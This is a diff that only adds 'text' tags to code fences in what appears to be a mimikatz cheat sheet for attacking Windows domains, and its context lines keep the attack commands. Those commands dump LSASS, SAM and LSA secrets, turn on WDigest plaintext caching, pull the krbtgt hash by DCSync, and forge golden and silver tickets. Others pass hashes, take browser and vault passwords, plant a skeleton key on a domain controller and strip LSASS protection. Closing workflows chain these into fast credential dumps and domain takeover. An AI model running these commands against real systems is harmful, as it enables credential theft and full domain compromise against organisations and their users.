@@ -19,7 +19,7 @@ impersonation, and ticket attacks.
 
 SeDebugPrivilege is required for most operations. Enable first:
 
-```
+```text
 privilege::debug
 ```
 
@@ -34,7 +34,7 @@ Run from admin shell. If UAC active: run mimikatz.exe as Administrator.
 Dump all cached credentials from LSASS — NTLM hashes, plaintext (if WDigest
 enabled), Kerberos keys.
 
-```
+```text
 privilege::debug
 sekurlsa::logonpasswords
 ```
@@ -50,13 +50,13 @@ sekurlsa::logonpasswords
 
 Dump WDigest credentials (requires WDigest provider active).
 
-```
+```text
 sekurlsa::wdigest
 ```
 
 **Enable WDigest for future logons (then wait for a new logon):**
 
-```
+```text
 # Registry — enable
 reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f
 
@@ -68,7 +68,7 @@ sekurlsa::wdigest
 
 Dump Windows Credential Manager stored credentials.
 
-```
+```text
 sekurlsa::credman
 ```
 
@@ -76,7 +76,7 @@ sekurlsa::credman
 
 Dump MSV1_0 auth provider credentials (NTLM hashes, domain creds).
 
-```
+```text
 sekurlsa::msv
 ```
 
@@ -84,7 +84,7 @@ sekurlsa::msv
 
 Dump Kerberos provider (AES keys, cached passwords).
 
-```
+```text
 sekurlsa::kerberos
 ```
 
@@ -94,7 +94,7 @@ Dump Kerberos encryption keys only (AES128 / AES256 / DES / RC4) — tighter
 output than `logonpasswords` when you just need keys for `kerberos::golden
 /aes256:` or offline cracking.
 
-```
+```text
 sekurlsa::ekeys
 ```
 
@@ -106,7 +106,7 @@ sekurlsa::ekeys
 
 Dump local SAM database hashes (local accounts).
 
-```
+```text
 privilege::debug
 token::elevate
 lsadump::sam
@@ -117,7 +117,7 @@ lsadump::sam
 Dump LSA secrets (service account passwords, DPAPI master keys, machine account
 hash, cached domain credentials).
 
-```
+```text
 token::elevate
 lsadump::secrets
 ```
@@ -133,7 +133,7 @@ lsadump::secrets
 
 Dump cached domain credentials (MS-CACHE v2) — offline crackable.
 
-```
+```text
 token::elevate
 lsadump::cache
 ```
@@ -145,7 +145,7 @@ Crack: `hashcat -a 0 -m 2100 cache_hashes.txt wordlist.txt`
 DCSync — pull any account's hash from DC using replication API. Requires DA or
 explicit replication rights.
 
-```
+```text
 # Single account
 lsadump::dcsync /domain:corp.local /user:krbtgt
 lsadump::dcsync /domain:corp.local /user:administrator
@@ -161,7 +161,7 @@ lsadump::dcsync /domain:corp.local /user:krbtgt /dc:dc01.corp.local
 
 Dump LSA online (patch LSA in memory).
 
-```
+```text
 lsadump::lsa /patch
 lsadump::lsa /inject
 lsadump::lsa /inject /name:krbtgt_8245   # RODC krbtgt — extracts AES256 key needed for RODC golden ticket
@@ -184,7 +184,7 @@ captured by the calling tool.
 **Solution**: use mimikatz's built-in `log` command to write output to a file on
 the target, then retrieve the file via SMB.
 
-```
+```text
 # Run via service/smbexec — output to file
 mimikatz.exe "privilege::debug" "log C:\Windows\Temp\mk.txt" "lsadump::lsa /inject /name:krbtgt_8245" "exit"
 
@@ -203,7 +203,7 @@ empty files because the service process has no console handles.
 
 List and dump Kerberos tickets from LSASS memory.
 
-```
+```text
 sekurlsa::tickets
 sekurlsa::tickets /export   # save .kirbi files to disk
 ```
@@ -212,7 +212,7 @@ sekurlsa::tickets /export   # save .kirbi files to disk
 
 List current session tickets.
 
-```
+```text
 kerberos::list
 kerberos::list /export
 ```
@@ -221,7 +221,7 @@ kerberos::list /export
 
 Pass-the-Ticket — inject .kirbi ticket into current logon session.
 
-```
+```text
 kerberos::ptt ticket.kirbi
 kerberos::ptt C:\path\to\ticket.kirbi
 
@@ -233,7 +233,7 @@ klist
 
 Remove all Kerberos tickets from session (clean up).
 
-```
+```text
 kerberos::purge
 ```
 
@@ -246,7 +246,7 @@ is reset twice).
 
 **Requirements:** krbtgt NTLM hash, domain SID, domain name, target username.
 
-```
+```text
 # Get krbtgt hash + domain SID
 lsadump::dcsync /domain:corp.local /user:krbtgt
 
@@ -277,7 +277,7 @@ Forge TGS for specific service using service account hash — does not touch DC
 
 **Requirements:** service account NTLM hash, domain SID, SPN, target username.
 
-```
+```text
 # Forge Silver Ticket for CIFS on target machine
 kerberos::golden /user:administrator /domain:corp.local /sid:S-1-5-21-... /target:server.corp.local /service:cifs /rc4:SERVICE_NTLM_HASH /ptt
 
@@ -297,7 +297,7 @@ kerberos::golden /user:administrator /domain:corp.local /sid:S-1-5-21-... /targe
 
 Spawn process using NTLM hash without knowing plaintext password.
 
-```
+```text
 sekurlsa::pth /user:administrator /domain:corp.local /ntlm:NTLM_HASH /run:cmd.exe
 
 # With AES256 (Kerberos PTK)
@@ -314,7 +314,7 @@ sekurlsa::pth /user:administrator /domain:corp.local /ntlm:HASH /run:"mmc.exe"
 Impersonate tokens from other processes — escalate or pivot without credential
 extraction.
 
-```
+```text
 # List available tokens
 token::list
 
@@ -333,7 +333,7 @@ token::revert
 
 **Workflow: elevate for LSA ops**
 
-```
+```text
 privilege::debug
 token::elevate
 lsadump::sam
@@ -350,7 +350,7 @@ and more.
 
 ### Browser credentials (Chrome, Edge)
 
-```
+```text
 # Chrome/Edge saved passwords (user context)
 dpapi::chrome /in:"%localappdata%\Google\Chrome\User Data\Default\Login Data" /unprotect
 
@@ -362,7 +362,7 @@ dpapi::chrome /in:"%localappdata%\Microsoft\Edge\User Data\Default\Login Data" /
 
 ### Windows Credential Vault
 
-```
+```text
 # List vault credentials
 vault::list
 
@@ -372,7 +372,7 @@ vault::cred /patch
 
 ### Generic DPAPI blob decryption
 
-```
+```text
 # Get DPAPI system key (from LSA secrets — needs SYSTEM)
 token::elevate
 lsadump::secrets
@@ -392,7 +392,7 @@ dpapi::wifi /in:"%programdata%\Microsoft\Wlansvc\Profiles\Interfaces\{GUID}\{PRO
 
 ### RDP saved credentials
 
-```
+```text
 # Cmdkey-stored RDP credentials
 dpapi::rdg /unprotect
 ```
@@ -401,7 +401,7 @@ dpapi::rdg /unprotect
 
 ## 9. Crypto / Certificates
 
-```
+```text
 # List certificates in current user store
 crypto::certificates
 
@@ -456,7 +456,7 @@ copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYS
 
 **Parse dump offline (on attacker machine):**
 
-```
+```text
 sekurlsa::minidump lsass.dmp
 sekurlsa::logonpasswords
 ```
@@ -546,7 +546,7 @@ passwords keep working. Memory-only — gone on DC reboot.
 **Requirements**: DA (or equivalent local admin on the DC), SeDebugPrivilege,
 code execution on the DC itself.
 
-```
+```text
 # On the DC, as SYSTEM/DA
 privilege::debug
 misc::skeleton
@@ -570,7 +570,7 @@ dir \\dc.corp.local\c$ /user:corp.local\administrator   # prompt → mimikatz
 - **PPL bypass first** if LSASS runs as PPL (Win10/Server 2016+ with
   `RunAsPPL=1`):
 
-  ```
+  ```text
   privilege::debug
   !+                                        # load mimidrv.sys
   !processprotect /process:lsass.exe /remove
@@ -602,7 +602,7 @@ is memory-only.
 
 ### Post-shell: dump all creds fast
 
-```
+```text
 privilege::debug
 token::elevate
 sekurlsa::logonpasswords
@@ -614,7 +614,7 @@ exit
 
 ### PTH → lateral movement → DCSync
 
-```
+```text
 # 1. Extract NTLM from SAM
 sekurlsa::logonpasswords
 
@@ -630,7 +630,7 @@ kerberos::golden /user:administrator /domain:corp.local /sid:S-1-5-21-... /krbtg
 
 ### Browser credential harvest
 
-```
+```text
 privilege::debug
 token::elevate
 dpapi::chrome /in:"%localappdata%\Google\Chrome\User Data\Default\Login Data" /unprotect
